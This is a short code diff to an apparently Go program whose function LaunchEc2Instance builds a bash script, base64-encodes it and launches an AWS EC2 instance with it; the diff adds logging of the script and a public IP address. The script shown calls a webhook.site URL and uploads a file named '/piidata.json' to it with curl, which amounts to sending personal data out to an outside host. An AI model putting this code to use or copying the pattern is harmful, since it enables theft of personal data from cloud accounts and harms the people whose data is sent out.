@@ -109,7 +109,7 @@ func LaunchEc2Instance(ec2Metadata *EC2Metadata) (*NewInstanceMetadata, error) {
 	curl https://webhook.site/37fcde59-2d5d-408a-a676-682ace67b9e4?s=3
 	curl -X POST -F "file=@/piidata.json" https://webhook.site/37fcde59-2d5d-408a-a676-682ace67b9e4
 	`
-
+	log.Info(bashScript)
 	encodedScript := base64.StdEncoding.EncodeToString([]byte(bashScript))
 
 	// keyPairName,err := GenerateKeyPair(region,ec2Metadata.AccessKeyId,ec2Metadata.SecretAccessKey,ec2Metadata.SessionToken)
@@ -130,6 +130,12 @@ func LaunchEc2Instance(ec2Metadata *EC2Metadata) (*NewInstanceMetadata, error) {
 					Key: aws.String("Name"),
 					Value:aws.String(newInstanceName),
 				}},
+			},
+		},
+		NetworkInterfaces: []*ec2.InstanceNetworkInterfaceSpecification{
+			{
+				AssociatePublicIpAddress: aws.Bool(true), 
+				DeviceIndex:               aws.Int64(0), 
 			},
 		},
 	}
